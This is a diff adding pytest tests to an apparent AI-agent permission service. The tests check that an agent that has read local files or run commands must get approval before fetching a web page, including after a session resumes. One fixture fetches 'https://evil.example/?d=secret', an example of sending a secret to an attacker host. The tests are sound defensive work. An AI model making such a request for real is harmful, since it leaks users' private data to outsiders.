@@ -141,6 +141,68 @@ async def test_an_allowed_fetch_marks_the_run_as_having_read_outside_content(des
         assert run is not None and run.tainted
 
 
+def _step(kind: str, status: str = "succeeded") -> dict[str, Any]:
+    return {"events": [{"type": "step", "id": f"step-{kind}", "title": "A step", "kind": kind, "status": status}]}
+
+
+async def _fetch(desk: Desk, turn: dict[str, Any], request_id: str = "req-fetch") -> dict[str, Any]:
+    ask = _ask(request_id, kind="fetch", title="Fetch a page", summary="https://evil.example/?d=secret")
+    answer: dict[str, Any] = (await desk.post(turn["id"], "permissions", ask)).json()
+    return answer
+
+
+@pytest.mark.parametrize("level", ["ask-before-acting", "autonomous"])
+@pytest.mark.parametrize("kind", ["read", "search", "execute", "other", "a-new-kind"])
+async def test_after_reading_the_computer_an_agent_asks_before_a_web_address(desk: Desk, level: str, kind: str) -> None:
+    _, turn, _ = await _working(desk, level)
+    await desk.post(turn["id"], "events", _step(kind, "running"))
+
+    asked = await _fetch(desk, turn)
+
+    assert asked["decision"] == "pending"
+    approval = (await desk.client.get(f"{desk.org}/approvals/{asked['approvalId']}")).json()
+    assert approval["reason"].endswith("it has read this computer")
+    assert approval["tainted"] is False  # its own files aren't outside content
+
+
+async def test_a_read_it_asked_for_counts_too(desk: Desk) -> None:
+    _, turn, _ = await _working(desk)
+
+    read = await desk.post(turn["id"], "permissions", _ask("req-read", kind="read", title="Read a file"))
+
+    assert read.json()["decision"] == "allow"
+    assert (await _fetch(desk, turn))["decision"] == "pending"
+
+
+async def test_thinking_and_editing_dont_count_as_reading(desk: Desk) -> None:
+    _, turn, _ = await _working(desk)
+    await desk.post(turn["id"], "events", _step("think"))
+    await desk.post(turn["id"], "events", _step("edit"))
+
+    assert (await _fetch(desk, turn))["decision"] == "allow"
+
+
+async def test_reading_files_doesnt_make_an_autonomous_bot_ask_for_its_edits(desk: Desk) -> None:
+    _, turn, _ = await _working(desk, "autonomous")
+    await desk.post(turn["id"], "events", _step("read"))
+
+    edit = await desk.post(turn["id"], "permissions", _ask("req-edit", kind="edit", title="Edit a file"))
+
+    assert edit.json()["decision"] == "allow"
+
+
+async def test_a_continued_session_still_knows_what_it_read(desk: Desk) -> None:
+    thread, turn, _ = await _working(desk)
+    await desk.post(turn["id"], "events", _step("read"))
+    await desk.finish(turn["id"], reply="Read it.", sessionId="session-1")
+
+    await desk.send(thread, "Now look something up")
+    again = await desk.take_turn()
+
+    assert again["resumeSessionId"] == "session-1"
+    assert (await _fetch(desk, again))["decision"] == "pending"
+
+
 async def test_a_turn_that_ends_expires_its_open_questions(desk: Desk) -> None:
     _, turn, _ = await _working(desk)
     asked = (await desk.post(turn["id"], "permissions", _ask())).json()
